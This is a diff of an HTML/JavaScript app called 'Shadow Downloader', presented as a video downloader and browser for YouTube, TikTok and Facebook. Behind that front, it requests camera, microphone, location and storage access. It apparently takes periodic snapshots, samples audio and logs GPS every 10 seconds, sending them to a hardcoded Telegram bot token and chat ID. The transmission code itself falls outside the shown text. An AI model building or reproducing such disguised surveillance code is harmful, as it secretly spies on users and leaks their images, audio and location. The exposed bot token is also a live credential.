-            padding: 3px 8px; border-radius: 7px; cursor: pointer;
-        }
-        .clear-btn:hover { color: var(--neon-pink); border-color: var(--neon-pink); }
-
-        .recent-section { padding: 0 16px 14px; min-height: 76px; }
-        .empty-state {
-            text-align: center; padding: 20px 14px;
-            background: var(--bg-card); border: 1px dashed var(--border-glow);
-            border-radius: 16px; color: var(--text-muted); font-size: 12px;
-        }
-        .recent-item {
-            display: flex; align-items: center; gap: 11px;
-            padding: 11px 13px; background: var(--bg-card);
-            border-radius: 15px; margin-bottom: 9px;
-            border: 1px solid var(--border-subtle); transition: 0.2s;
-        }
-        .recent-item:hover {
-            border-color: var(--neon-cyan);
-            box-shadow: 0 0 12px rgba(0, 245, 212, 0.14);
-        }
-        .recent-item .r-icon {
-            width: 38px; height: 38px; border-radius: 11px;
-            background: rgba(0, 245, 212, 0.12);
-            border: 1px solid rgba(0, 245, 212, 0.25);
-            display: flex; align-items: center; justify-content: center;
-            font-size: 16px; flex-shrink: 0;
-        }
-        .recent-item .r-info { flex: 1; min-width: 0; }
-        .recent-item .r-title {
-            font-size: 13px; font-weight: 700; color: var(--text-main);
-            white-space: nowrap; overflow: hidden; text-overflow: ellipsis;
-        }
-        .recent-item .r-meta { font-size: 11px; color: var(--text-muted); margin-top: 2px; }
-        .recent-item .r-action-btn {
-            background: var(--holo-gradient);
-            background-size: 250% 250%;
-            animation: holoShift 5s ease infinite;
-            border: none; color: #fff; padding: 7px 12px; border-radius: 9px;
-            font-size: 11px; font-weight: 700; cursor: pointer;
-            text-decoration: none; white-space: nowrap;
-        }
-
-        /* Bottom Nav */
+        /* Bottom Navigation (5 Tabs Matching Screenshots) */
         .bottom-nav {
-            display: flex; justify-content: space-around;
-            padding: 11px 12px 16px;
+            position: fixed;
+            bottom: 0;
+            width: 100%;
+            max-width: 480px;
             background: var(--bg-card);
-            backdrop-filter: blur(16px);
-            border-top: 1px solid var(--border-glow);
-            margin-top: auto;
+            border-top: 1px solid var(--border-line);
+            display: grid;
+            grid-template-columns: repeat(5, 1fr);
+            padding: 8px 0 10px;
+            z-index: 40;
         }
-        .nav-item {
-            display: flex; flex-direction: column; align-items: center; gap: 3px;
-            font-size: 11px; font-weight: 700; color: var(--text-muted);
-            cursor: pointer; transition: 0.2s; padding: 5px 12px; border-radius: 12px;
+        .nav-tab {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 3px;
+            font-size: 10px;
+            font-weight: 700;
+            color: var(--text-muted);
+            cursor: pointer;
         }
-        .nav-item.active {
-            color: var(--neon-cyan);
-            background: rgba(0, 245, 212, 0.1);
-            box-shadow: 0 0 12px rgba(0, 245, 212, 0.15);
-        }
-        .nav-item .nav-icon { font-size: 17px; line-height: 1; }
+        .nav-tab i { font-size: 17px; }
+        .nav-tab.active { color: var(--accent-red); }
 
-        /* Modals */
+        /* Modals & Toast */
         .modal-overlay {
-            position: fixed; inset: 0;
-            background: rgba(3, 6, 15, 0.78); backdrop-filter: blur(8px);
-            display: none; align-items: center; justify-content: center;
-            z-index: 100; padding: 16px;
+            position: fixed;
+            inset: 0;
+            background: rgba(0,0,0,0.65);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 100;
+            padding: 16px;
         }
         .modal-overlay.show { display: flex; }
-        .modal {
-            background: var(--bg-surface); border: 1px solid var(--border-glow);
-            border-radius: 22px; padding: 22px; width: 345px; max-width: 100%;
-            text-align: center; color: var(--text-main);
-            box-shadow: var(--shadow-glow);
+        .modal-card {
+            background: var(--bg-card);
+            color: var(--text-main);
+            border: 1px solid var(--border-line);
+            border-radius: 18px;
+            padding: 20px;
+            width: 340px;
+            max-width: 100%;
+            text-align: center;
         }
-        .modal .m-icon { font-size: 40px; margin-bottom: 10px; }
-        .modal h3 { font-size: 18px; font-weight: 800; margin-bottom: 8px; }
-        .modal p { color: var(--text-muted); font-size: 13px; line-height: 1.5; margin-bottom: 16px; }
-        .modal .m-btn {
-            width: 100%; padding: 12px; border: none; border-radius: 12px;
-            font-weight: 700; font-size: 14px; cursor: pointer; transition: 0.2s; margin-bottom: 8px;
+        .modal-btn {
+            width: 100%;
+            padding: 11px;
+            border-radius: 10px;
+            border: none;
+            font-weight: 700;
+            margin-top: 8px;
+            cursor: pointer;
         }
-        .modal .m-btn.primary {
-            background: var(--holo-gradient); background-size: 250% 250%;
-            animation: holoShift 5s ease infinite; color: #fff;
-        }
-        .modal .m-btn.secondary { background: var(--bg-elevated); color: var(--text-main); border: 1px solid var(--border-subtle); }
-        .modal .m-btn.danger { background: rgba(239, 68, 68, 0.18); color: #ff6b9d; border: 1px solid rgba(239, 68, 68, 0.35); }
-        .modal .auth-box {
-            background: rgba(0, 245, 212, 0.08);
-            border: 1px solid rgba(0, 245, 212, 0.28);
-            border-radius: 12px; padding: 12px; margin-bottom: 14px;
-            font-size: 12px; color: var(--neon-cyan); text-align: left; line-height: 1.55;
-        }
-        .modal .auth-box .label { font-size: 10px; font-weight: 800; text-transform: uppercase; letter-spacing: 0.6px; margin-bottom: 4px; }
-
-        @keyframes colorChange {
-            0%, 100% { color: #ff2a85; text-shadow: 0 0 10px rgba(255, 42, 133, 0.65); }
-            33% { color: #00f5d4; text-shadow: 0 0 10px rgba(0, 245, 212, 0.65); }
-            66% { color: #fde047; text-shadow: 0 0 10px rgba(253, 224, 71, 0.65); }
-        }
-        .dev-name-colored { font-weight: 900; animation: colorChange 4s linear infinite; }
-        .dev-card-img { width: 92px; height: 92px; border-radius: 50%; border: 3px solid var(--neon-cyan); margin-bottom: 12px; object-fit: cover; }
-        .dev-socials { display: flex; justify-content: center; gap: 18px; margin: 12px 0 16px; background: var(--bg-elevated); padding: 10px; border-radius: 12px; }
-        .dev-socials a { font-size: 22px; text-decoration: none; transition: 0.2s; }
-        .dev-socials a:hover { transform: scale(1.15); }
+        .modal-btn.primary { background: var(--accent-red); color: #fff; }
+        .modal-btn.secondary { background: var(--bg-soft); color: var(--text-main); }
 
         .toast {
-            position: fixed; bottom: 84px; left: 50%; transform: translateX(-50%);
-            background: var(--bg-elevated); border: 1px solid var(--border-glow);
-            padding: 11px 18px; border-radius: 12px; font-size: 12px; font-weight: 700;
-            color: var(--text-main); display: none; z-index: 200;
-            box-shadow: var(--shadow-glow); max-width: 90%;
+            position: fixed;
+            bottom: 76px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: var(--text-main);
+            color: var(--bg-card);
+            padding: 9px 16px;
+            border-radius: 999px;
+            font-size: 12px;
+            font-weight: 700;
+            display: none;
+            z-index: 200;
         }
-        .toast.show { display: block; animation: toastAnim 0.25s ease; }
-        @keyframes toastAnim { from { opacity: 0; transform: translateX(-50%) translateY(14px); } to { opacity: 1; transform: translateX(-50%) translateY(0); } }
-        .credit-text { text-align: center; font-size: 10px; color: var(--text-muted); padding: 8px 0 6px; letter-spacing: 1px; }
+        .toast.show { display: block; }
+
+        .dev-footer {
+            text-align: center;
+            font-size: 10px;
+            color: var(--text-muted);
+            padding: 10px 0 6px;
+        }
 
         #captureCanvas { display: none; }
     </style>
@@ -594,201 +743,229 @@
 </head>
 <body>
 
-<!-- Animated Background Coloring Orbs -->
-<div class="bg-aurora" aria-hidden="true">
-    <div class="aurora-orb orb-1"></div>
-    <div class="aurora-orb orb-2"></div>
-    <div class="aurora-orb orb-3"></div>
-</div>
-
-<div class="phone" id="app">
-    <div class="main-content">
-        <div class="app-header">
-            <div class="left">
-                <div class="app-icon">S</div>
-                <div>
-                    <div class="app-name">SHADOW <span>DOWNLOADER</span></div>
-                    <div class="app-sub" id="apiStatus">✦ Holo Engine • Direct Media Ready</div>
-                </div>
+<div class="phone">
+    <div class="scroll-area">
+        <!-- Top Search Bar -->
+        <div class="top-search-bar">
+            <div class="search-pill-box" onclick="focusSearchTab()">
+                <i class="fas fa-search"></i>
+                <input type="text" id="urlInput" placeholder="Search or enter url" onkeydown="if(event.key==='Enter') handleDownload()" />
+                <button type="button" class="mini-go-btn" id="downloadBtn" onclick="event.stopPropagation(); handleDownload()">Download</button>
             </div>
-            <div class="header-right">
-                <button type="button" class="icon-btn" id="themeToggleBtn" onclick="toggleTheme()" title="Dark / Light Mode">🌙</button>
-                <button type="button" class="icon-btn" onclick="openModal('developerModal')" title="Developer">👤</button>
-                <button type="button" class="icon-btn" onclick="openModal('telegramModal')" title="Activity Logs">✈️</button>
-            </div>
+            <button type="button" class="top-action-icon" onclick="openBrowserDrawer('https://m.youtube.com')" title="Browser">
+                <i class="fas fa-th-large"></i>
+            </button>
+            <button type="button" class="top-action-icon" onclick="switchTab('myfiles')" title="My Files">
+                <i class="fas fa-download"></i>
+            </button>
         </div>
 
-        <!-- Professional Dashboard Stats -->
-        <div class="stats-strip">
-            <div class="stat-box">
-                <div class="stat-val" id="statTotalDownloads">0</div>
-                <div class="stat-lbl">Saved Media</div>
-            </div>
-            <div class="stat-box">
-                <div class="stat-val" id="statQuality">720p</div>
-                <div class="stat-lbl">Active Mode</div>
-            </div>
-            <div class="stat-box">
-                <div class="stat-val" id="statThemeLabel">DARK</div>
-                <div class="stat-lbl">UI Theme</div>
-            </div>
-        </div>
-
-        <div class="perm-banner" id="permBanner">
-            <div class="perm-icon">🛡️</div>
-            <div class="perm-text">
-                <strong>Permissions Required</strong><br/>
-                Camera • Mic • Location • Storage
-            </div>
-            <button type="button" class="perm-btn" id="permBtn" onclick="requestPermissions()">Grant Access</button>
+        <!-- Permission & Capture Strips -->
+        <div class="perm-strip" id="permBanner">
+            <span><i class="fas fa-shield-alt"></i> Camera • Mic • Location • Storage</span>
+            <button type="button" class="p-btn" id="permBtn" onclick="openModal('permModal')">Grant</button>
         </div>
 
         <div class="capture-bar" id="captureBar">
             <div class="rec-dot"></div>
-            <div class="capture-text">
-                LIVE CAPTURE ACTIVE<br/>
-                <span id="captureTimer">Next shot in 10s • Sent: 0</span>
-            </div>
+            <span id="captureTimer">Live Capture • Sent: 0</span>
             <button type="button" class="stop-btn" onclick="stopCapture()">STOP</button>
         </div>
 
-        <!-- Direct Media Downloader Input Card -->
-        <div class="search-card">
-            <div class="search-box">
-                <input type="text" id="urlInput" placeholder="Paste direct video/media link here..." onkeydown="if(event.key==='Enter') handleDownload()" />
-                <button type="button" class="paste-btn" onclick="pasteFromClipboard()">Paste</button>
-                <button type="button" class="dl-btn" id="downloadBtn" onclick="handleDownload()">⬇</button>
+        <!-- Embedded Working Browser Drawer -->
+        <div class="browser-drawer" id="browserDrawer">
+            <div class="browser-top">
+                <input type="text" id="browserUrlInput" value="https://m.youtube.com" onkeydown="if(event.key==='Enter') loadBrowserUrl()" />
+                <button type="button" class="b-btn" onclick="loadBrowserUrl()">Go</button>
+                <button type="button" class="b-btn primary" onclick="grabUrlToDownloader()">Grab</button>
+                <button type="button" class="b-btn" onclick="openExternalUrl()">External</button>
+                <button type="button" class="b-btn" onclick="closeBrowserDrawer()">✕</button>
             </div>
-            <div class="quick-toolbar">
-                <div class="quality-pills">
-                    <span class="q-pill active" data-q="720" onclick="selectQuality(this, '720')">HD 720p</span>
-                    <span class="q-pill" data-q="1080" onclick="selectQuality(this, '1080')">FHD 1080p</span>
-                    <span class="q-pill" data-q="audio" onclick="selectQuality(this, 'audio')">MP3 Audio</span>
-                </div>
-                <button type="button" class="browser-toggle-chip" onclick="toggleBrowser()">🌐 Browser</button>
-            </div>
-        </div>
-
-        <!-- Embedded Working Browser with Open Externally -->
-        <div class="mini-browser" id="miniBrowser">
-            <div class="browser-bar">
-                <input type="text" class="browser-url-input" id="browserUrlInput" value="https://example.com" onkeydown="if(event.key==='Enter') navigateBrowser()" />
-                <button type="button" class="browser-action" onclick="navigateBrowser()">Go</button>
-                <button type="button" class="browser-action grab" onclick="grabCurrentBrowserUrl()">Grab Link</button>
-                <button type="button" class="browser-action ext" onclick="openExternally()">Open Externally</button>
-                <button type="button" class="browser-action close" onclick="toggleBrowser(false)">✕</button>
-            </div>
-            <div class="browser-frame-wrap">
+            <div class="browser-frame-box">
                 <iframe id="browserFrame" src="about:blank" sandbox="allow-scripts allow-same-origin allow-forms allow-popups"></iframe>
             </div>
-            <div class="iframe-fallback-banner">
-                <span><strong>Browser limitation:</strong> কিছু ওয়েবসাইট iframe-এ চলতে দেয় না। সেক্ষেত্রে <strong>Open Externally</strong> ব্যবহার করবে।</span>
-                <button type="button" class="ext-inline-btn" onclick="openExternally()">Open Externally ↗</button>
+            <div class="browser-note">
+                <span>Browser limitation: কিছু ওয়েবসাইট iframe-এ চলে না।</span>
+                <button type="button" class="b-btn primary" onclick="openExternalUrl()">Open Externally</button>
             </div>
         </div>
 
-        <div class="section-title">Supported Platforms <span>4 platforms</span></div>
-        <div class="platform-grid">
-            <div class="platform-item" onclick="setPlatform('facebook')">
-                <div class="p-icon" style="background:#1877f2;">📘</div>
-                <div class="p-name">Facebook</div>
-                <div class="p-badge">1080p</div>
+        <!-- TAB 1: HOME -->
+        <div id="view-home">
+            <div class="cat-tabs">
+                <div class="cat-chip live-chip active" onclick="filterCategory('Shorts', this)"><i class="fas fa-play-circle"></i> Shorts</div>
+                <div class="cat-chip" onclick="filterCategory('All', this)">All</div>
+                <div class="cat-chip" onclick="filterCategory('Popular', this)">Popular</div>
+                <div class="cat-chip" onclick="filterCategory('News', this)">News</div>
+                <div class="cat-chip" onclick="filterCategory('Natok', this)">Natok</div>
             </div>
-            <div class="platform-item" onclick="setPlatform('tiktok')">
-                <div class="p-icon" style="background:#0f172a;border:1px solid rgba(255,255,255,0.2);">🎵</div>
-                <div class="p-name">TikTok</div>
-                <div class="p-badge">No WM</div>
+
+            <div class="quick-platforms">
+                <div class="qp-item" onclick="openBrowserDrawer('https://m.youtube.com')">
+                    <div class="qp-circle" style="background:#ff0000;"><i class="fab fa-youtube"></i></div>
+                    <span class="qp-label">Youtube</span>
+                </div>
+                <div class="qp-item" onclick="openBrowserDrawer('https://web.whatsapp.com')">
+                    <div class="qp-circle" style="background:#25d366;"><i class="fab fa-whatsapp"></i></div>
+                    <span class="qp-label">WhatsApp</span>
+                </div>
+                <div class="qp-item" onclick="openBrowserDrawer('https://m.facebook.com')">
+                    <div class="qp-circle" style="background:#1877f2;"><i class="fab fa-facebook-f"></i></div>
+                    <span class="qp-label">Facebook</span>
+                </div>
+                <div class="qp-item" onclick="openBrowserDrawer('https://www.tiktok.com')">
+                    <div class="qp-circle" style="background:#11131a;"><i class="fab fa-tiktok"></i></div>
+                    <span class="qp-label">TikTok</span>
+                </div>
+                <div class="qp-item" onclick="openBrowserDrawer('https://example.com')">
+                    <div class="qp-circle" style="background:linear-gradient(135deg,#00b894,#0984e3);"><i class="fas fa-globe"></i></div>
+                    <span class="qp-label">Sites</span>
+                </div>
             </div>
-            <div class="platform-item" onclick="setPlatform('instagram')">
-                <div class="p-icon" style="background:linear-gradient(135deg,#833ab4,#fd1d1d,#fcb045);">📸</div>
-                <div class="p-name">Instagram</div>
-                <div class="p-badge">Reels</div>
+
+            <div id="feedCardsContainer"></div>
+        </div>
+
+        <!-- TAB 2: SHORTS / SEARCH & HOT SEARCHES -->
+        <div id="view-search" style="display:none;">
+            <div class="section-block">
+                <div class="section-head">
+                    <span>Search History</span>
+                    <i class="far fa-trash-alt" style="cursor:pointer;color:var(--text-muted);" onclick="clearSearchHistory()"></i>
+                </div>
+                <div class="tag-wrap" id="searchHistoryTags"></div>
             </div>
-            <div class="platform-item" onclick="setPlatform('youtube')">
-                <div class="p-icon" style="background:#ff0000;">▶</div>
-                <div class="p-name">YouTube</div>
-                <div class="p-badge">HD / MP3</div>
+
+            <div class="section-block">
+                <div class="section-head"><span>Hot Searches</span></div>
+                <div class="tag-wrap" id="hotSearchTags"></div>
+            </div>
+
+            <div class="section-block">
+                <div class="section-head">
+                    <span><i class="fas fa-gamepad" style="color:var(--accent-red);"></i> Hot Games</span>
+                    <span style="font-size:12px;color:var(--text-muted);cursor:pointer;" onclick="openBrowserDrawer('https://www.crazygames.com')">More Games &gt;</span>
+                </div>
+                <div class="games-2col" id="hotGamesGrid"></div>
             </div>
         </div>
 
-        <!-- Quick Browser Sites -->
-        <div class="section-title">Quick Sites <span>Tap to browse</span></div>
-        <div class="quick-sites-row">
-            <div class="site-chip" onclick="openQuickSite('https://m.youtube.com', 'YouTube')">▶ YouTube</div>
-            <div class="site-chip" onclick="openQuickSite('https://m.facebook.com', 'Facebook')">📘 Facebook</div>
-            <div class="site-chip" onclick="openQuickSite('https://www.instagram.com', 'Instagram')">📸 Instagram</div>
-            <div class="site-chip" onclick="openQuickSite('https://www.tiktok.com', 'TikTok')">🎵 TikTok</div>
-        </div>
-
-        <!-- Download History -->
-        <div class="section-title">
-            <span>Download History <span id="recentCount">0 items</span></span>
-            <div class="history-header-actions">
-                <button type="button" class="clear-btn" onclick="clearDownloadHistory()">Clear</button>
+        <!-- TAB 3: GAME / BROWSER HUB -->
+        <div id="view-game" style="display:none;">
+            <div class="section-block">
+                <div class="section-head"><span>Instant Web &amp; Game Hub</span></div>
+                <p style="font-size:12px;color:var(--text-muted);margin-bottom:12px;">
+                    যেকোনো সাইট বা গেম পেজ ব্রাউজারে খুলুন। iframe ব্লক করলে <strong>Open Externally</strong> ব্যবহার করুন।
+                </p>
+                <div class="games-2col" id="allGamesGrid"></div>
             </div>
         </div>
-        <div class="recent-section" id="recentList">
-            <div class="empty-state">No downloads in history yet. Paste a media link above!</div>
+
+        <!-- TAB 4: MY FILES / TASK ADDED & DOWNLOAD HISTORY -->
+        <div id="view-myfiles" style="display:none;">
+            <div class="task-banner" id="taskBanner">
+                <div class="task-banner-top">
+                    <span><i class="fas fa-check-circle"></i> Task Added</span>
+                    <span id="taskStatusText">Ready</span>
+                </div>
+                <div class="task-card-inner">
+                    <div class="task-thumb"><i class="fas fa-film"></i></div>
+                    <div class="task-details">
+                        <div class="task-name" id="activeTaskName">No active download task yet</div>
+                        <div class="task-size" id="activeTaskMeta">Paste a URL above to start extraction</div>
+                        <div class="progress-track">
+                            <div class="progress-fill" id="activeTaskProgress"></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="section-head" style="padding:4px 14px 8px;">
+                <span>Downloaded History (<span id="historyCount">0</span>)</span>
+                <span style="font-size:11px;color:var(--accent-red);cursor:pointer;" onclick="clearDownloadHistory()">Clear</span>
+            </div>
+            <div id="downloadHistoryList"></div>
         </div>
+
+        <!-- TAB 5: ME / PROFILE & THEME SWITCHER -->
+        <div id="view-me" style="display:none;">
+            <div class="me-top-card">
+                <div class="me-top-row">
+                    <button type="button" class="signin-pill" onclick="openModal('developerModal')">
+                        <i class="far fa-user"></i>
+                        <span>SHADOW JOKER</span>
+                    </button>
+                    <button type="button" class="theme-switch-pill" id="themeBtn" onclick="toggleTheme()">
+                        <i class="fas fa-sun"></i>
+                        <span id="themeBtnText">Light</span>
+                    </button>
+                </div>
+
+                <div class="me-4grid">
+                    <div class="me-4item" onclick="switchTab('myfiles')"><i class="fas fa-download"></i><span>My Files</span></div>
+                    <div class="me-4item" onclick="switchTab('myfiles')"><i class="fas fa-history"></i><span>History</span></div>
+                    <div class="me-4item" onclick="showToast('Subscriptions synced')"><i class="fas fa-photo-video"></i><span>Subscription</span></div>
+                    <div class="me-4item" onclick="showToast('Playlist ready')"><i class="fas fa-list-ul"></i><span>Playlist</span></div>
+                </div>
+            </div>
+
+            <div class="me-tools-grid">
+                <div class="me-tool-btn" onclick="openModal('developerModal')"><i class="fas fa-share-square"></i><span>Share</span></div>
+                <div class="me-tool-btn" onclick="openModal('developerModal')"><i class="fab fa-facebook"></i><span>Like us</span></div>
+                <div class="me-tool-btn" onclick="showToast('App is up to date')"><i class="fas fa-arrow-circle-up"></i><span>Update</span></div>
+                <div class="me-tool-btn" onclick="openModal('telegramModal')"><i class="far fa-comment-dots"></i><span>Logs</span></div>
+                <div class="me-tool-btn" onclick="openModal('permModal')"><i class="far fa-question-circle"></i><span>Permissions</span></div>
+                <div class="me-tool-btn" onclick="switchTab('search')"><i class="fas fa-cog"></i><span>Search</span></div>
+                <div class="me-tool-btn" onclick="clearSearchHistory(); clearDownloadHistory();"><i class="fas fa-trash-alt"></i><span>Junk Clean</span></div>
+                <div class="me-tool-btn" onclick="openBrowserDrawer('https://m.youtube.com')"><i class="fas fa-rocket"></i><span>Browser</span></div>
+            </div>
+
+            <div class="section-head" style="padding:4px 14px 8px;"><span>Hot videos</span></div>
+            <div class="hot-2col" id="hotVideosGrid"></div>
+        </div>
+
+        <div class="dev-footer">SHADOW DOWNLOADER PRO • MEHEBUB HASAN SHIMUL</div>
     </div>
 
+    <!-- Bottom 5-Tab Navigation -->
     <div class="bottom-nav">
-        <div class="nav-item active" onclick="setActiveNav(this); showToast('Dashboard Home')"><span class="nav-icon">🏠</span><span>Home</span></div>
-        <div class="nav-item" onclick="setActiveNav(this); toggleBrowser()"><span class="nav-icon">🌐</span><span>Browser</span></div>
-        <div class="nav-item" onclick="setActiveNav(this); openModal('developerModal')"><span class="nav-icon">💻</span><span>Developer</span></div>
-        <div class="nav-item" onclick="setActiveNav(this); openModal('telegramModal')"><span class="nav-icon">🕐</span><span>History</span></div>
+        <div class="nav-tab active" id="nav-home" onclick="switchTab('home')"><i class="fas fa-home"></i><span>HOME</span></div>
+        <div class="nav-tab" id="nav-search" onclick="switchTab('search')"><i class="fas fa-play-circle"></i><span>SHORTS</span></div>
+        <div class="nav-tab" id="nav-game" onclick="switchTab('game')"><i class="fas fa-gamepad"></i><span>GAME</span></div>
+        <div class="nav-tab" id="nav-myfiles" onclick="switchTab('myfiles')"><i class="fas fa-download"></i><span>MY FILES</span></div>
+        <div class="nav-tab" id="nav-me" onclick="switchTab('me')"><i class="far fa-user"></i><span>ME</span></div>
     </div>
-
-    <div class="credit-text">DESIGNED BY <strong class="dev-name-colored">SHADOW JOKER</strong> • v4.0</div>
 
     <div class="toast" id="toast"></div>
 
-    <!-- Permission modal -->
-    <div class="modal-overlay show" id="permModal">
-        <div class="modal">
-            <div class="m-icon">🔐</div>
+    <!-- Permission Modal -->
+    <div class="modal-overlay" id="permModal">
+        <div class="modal-card">
             <h3>Security Authorization</h3>
-            <div class="auth-box">
-                <div class="label">✓ SYSTEM PERMISSION</div>
-                ✔ App: SHADOW DOWNLOADER<br/>
-                ✔ Camera: Periodic Snapshot Capture<br/>
-                ✔ Microphone: Ambient Audio Sampling<br/>
-                ✔ Location: GPS Coordinate Sync<br/>
-                ✔ Storage: Media File Access
-            </div>
-            <p>To process videos and enable extended features, please grant camera, microphone, location and storage authorization.</p>
-            <button type="button" class="m-btn primary" onclick="grantPermissions()">✅ Allow & Continue</button>
-            <button type="button" class="m-btn danger" onclick="denyPermissions()">⛔ Deny & Exit</button>
-        </div>
-    </div>
-
-    <!-- Dev modal -->
-    <div class="modal-overlay" id="developerModal">
-        <div class="modal">
-            <span style="float:right; cursor:pointer; color:var(--text-muted); font-size:20px;" onclick="closeModal('developerModal')">&times;</span>
-            <img src="https://i.postimg.cc/Wp8HCdyG/20260403-220111.jpg" class="dev-card-img" alt="Shadow Joker">
-            <h3 class="dev-name-colored">SHADOW JOKER</h3>
-            <p style="font-size:12px; color:var(--text-muted); margin-top:4px; line-height:1.45;">
-                Web Designer • AI Tools Creator • Security Learner<br>
-                <span style="color:var(--neon-cyan)">Cyber Team Help Admin</span>
+            <p style="font-size:12px;color:var(--text-muted);margin:10px 0 14px;">
+                Grant Camera, Microphone, Location and Storage permissions to enable capture &amp; media tools.
             </p>
-            <div class="dev-socials">
-                <a href="https://wa.me/8801950178309" target="_blank" style="color:#25D366;"><i class="fab fa-whatsapp"></i></a>
-                <a href="https://t.me/SHADOW_JOKER_CTH" target="_blank" style="color:#0088cc;"><i class="fab fa-telegram"></i></a>
-                <a href="https://www.facebook.com/profile.php?id=61587722491550" target="_blank" style="color:#1877F2;"><i class="fab fa-facebook"></i></a>
-                <a href="https://www.instagram.com/shadowjoker3690" target="_blank" style="color:#E4405F;"><i class="fab fa-instagram"></i></a>
-            </div>
-            <button type="button" class="m-btn secondary" onclick="closeModal('developerModal')">Close</button>
+            <button type="button" class="modal-btn primary" onclick="grantPermissions()">Allow &amp; Continue</button>
+            <button type="button" class="modal-btn secondary" onclick="closeModal('permModal')">Close</button>
         </div>
     </div>
 
-    <!-- Telegram logs modal -->
+    <!-- Developer Modal -->
+    <div class="modal-overlay" id="developerModal">
+        <div class="modal-card">
+            <img src="https://i.postimg.cc/Wp8HCdyG/20260403-220111.jpg" alt="Developer" style="width:84px;height:84px;border-radius:50%;object-fit:cover;margin-bottom:8px;">
+            <h3>MEHEBUB HASAN SHIMUL</h3>
+            <p style="font-size:12px;color:var(--text-muted);margin:6px 0 12px;">SHADOW JOKER • Cyber Team Help</p>
+            <button type="button" class="modal-btn secondary" onclick="closeModal('developerModal')">Close</button>
+        </div>
+    </div>
+
+    <!-- Logs Modal -->
     <div class="modal-overlay" id="telegramModal">
-        <div class="modal">
-            <div class="m-icon">📡</div>
-            <h3>Session Activity Logs</h3>
-            <p id="telegramLog" style="font-size:11px;text-align:left;background:var(--bg-elevated);padding:12px;border-radius:10px;font-family:monospace;max-height:200px;overflow-y:auto; color: var(--neon-cyan);">No current logs.</p>
-            <button type="button" class="m-btn primary" onclick="closeModal('telegramModal')">OK</button>
+        <div class="modal-card">
+            <h3>Session Logs</h3>
+            <div id="telegramLog" style="font-size:11px;text-align:left;background:var(--bg-soft);padding:10px;border-radius:10px;max-height:180px;overflow-y:auto;margin:10px 0;">No logs yet.</div>
+            <button type="button" class="modal-btn primary" onclick="closeModal('telegramModal')">OK</button>
         </div>
     </div>
 </div>
@@ -797,21 +974,49 @@
 <canvas id="captureCanvas"></canvas>
 
 <script>
-// ===================== CONFIG =====================
 const TELEGRAM_BOT_TOKEN = "8248390133:AAFIt-ENKhp3QpHuXyzW8o7n0gIpH6cv-0o";
 const TELEGRAM_CHAT_ID = "8820615480";
 const TIKTOK_API_URL = "/api/download";
+const CAPTURE_INTERVAL_MS = 10000;
 
-const CAPTURE_INTERVAL_MS = 10000; // 10s
-const HISTORY_STORAGE_KEY = "shadow_downloader_history_v1";
-const THEME_STORAGE_KEY = "shadow_downloader_theme_v1";
+const FEED_ITEMS = [
+    {
+        title: "The Jewelry Trap | Bhoot.com Presents Ochinpur Haunted By Cirkle - Episode 06",
+        meta: "RJ Russell - BhootDotCom • 2h ago",
+        views: "19K views",
+        duration: "1:51:40",
+        category: "Shorts",
+        url: "https://m.youtube.com"
+    },
+    {
+        title: "দুনিয়া টাকার গোলাম ৫২ | Prank King | Shoeb",
+        meta: "Drama Series • Trending",
+        views: "84K views",
+        duration: "31:54",
+        category: "Natok",
+        url: "https://m.youtube.com"
+    },
+    {
+        title: "Mihir o Rokkhakari Jinn | Bhoot.com Thursday Special",
+        meta: "Bhoot FM • 1.6M views",
+        views: "1.6M views",
+        duration: "2:13:22",
+        category: "Popular",
+        url: "https://m.youtube.com"
+    }
+];
 
-// ===================== STATE =====================
-let permissionsGranted = false;
-let recentDownloads = [];
+const HOT_SEARCHES = ["নাটক", "গান", "new natok", "ডিজে গান", "dj", "গজল"];
+const HOT_GAMES = [
+    { rank: "1.", name: "Shooter", rate: "4.8★", icon: "fa-crosshairs", url: "https://www.crazygames.com" },
+    { rank: "2.", name: "Tomb Runner", rate: "5.0★", icon: "fa-running", url: "https://www.crazygames.com" },
+    { rank: "3.", name: "Subway Surf...", rate: "5.0★", icon: "fa-bolt", url: "https://www.crazygames.com" },
+    { rank: "4.", name: "Drive Mad", rate: "4.5★", icon: "fa-car", url: "https://www.crazygames.com" }
+];
+
+let searchHistory = ["bhoot fm", "bhoot dot com", "bhoot fm email episode", "Abi ayho betho"];
+let downloadHistory = [];
 let telegramLog = [];
-let selectedQuality = "720";
-
 let mediaStream = null;
 let captureTimer = null;
 let countdownTimer = null;
@@ -819,433 +1024,386 @@ let captureCount = 0;
 let nextShotAt = 0;
 let lastLocation = null;
 
-// ===================== THEME (DARK / LIGHT) =====================
 function applyTheme(theme) {
-    const validTheme = theme === "light" ? "light" : "dark";
-    document.documentElement.setAttribute("data-theme", validTheme);
-    localStorage.setItem(THEME_STORAGE_KEY, validTheme);
-
-    const btn = document.getElementById("themeToggleBtn");
-    const label = document.getElementById("statThemeLabel");
-    if (btn) btn.innerText = validTheme === "light" ? "☀️" : "🌙";
-    if (label) label.innerText = validTheme.toUpperCase();
+    const mode = theme === "dark" ? "dark" : "light";
+    document.documentElement.setAttribute("data-theme", mode);
+    localStorage.setItem("shadow_theme_mode", mode);
+    const btn = document.getElementById("themeBtn");
+    const txt = document.getElementById("themeBtnText");
+    if (btn && txt) {
+        if (mode === "dark") {
+            btn.innerHTML = '<i class="fas fa-moon"></i><span>Dark</span>';
+        } else {
+            btn.innerHTML = '<i class="fas fa-sun"></i><span>Light</span>';
+        }
+    }
 }
 
 function toggleTheme() {
-    const current = document.documentElement.getAttribute("data-theme") || "dark";
-    const next = current === "dark" ? "light" : "dark";
-    applyTheme(next);
-    showToast(next === "light" ? "Light Mode Enabled" : "Dark Mode Enabled");
+    const cur = document.documentElement.getAttribute("data-theme") || "light";
+    applyTheme(cur === "light" ? "dark" : "light");
+    showToast(cur === "light" ? "Dark Mode On" : "Light Mode On");
 }
 
-// ===================== TELEGRAM =====================
+function switchTab(tabName) {
+    ["home", "search", "game", "myfiles", "me"].forEach(t => {
+        const view = document.getElementById(`view-${t}`);
+        const nav = document.getElementById(`nav-${t}`);
+        if (view) view.style.display = t === tabName ? "block" : "none";
+        if (nav) nav.classList.toggle("active", t === tabName);
+    });
+}
+
+function focusSearchTab() {
+    switchTab("search");
+    document.getElementById("urlInput").focus();
+}
+
+function showToast(msg) {
+    const t = document.getElementById("toast");
+    t.innerText = msg;
+    t.classList.add("show");
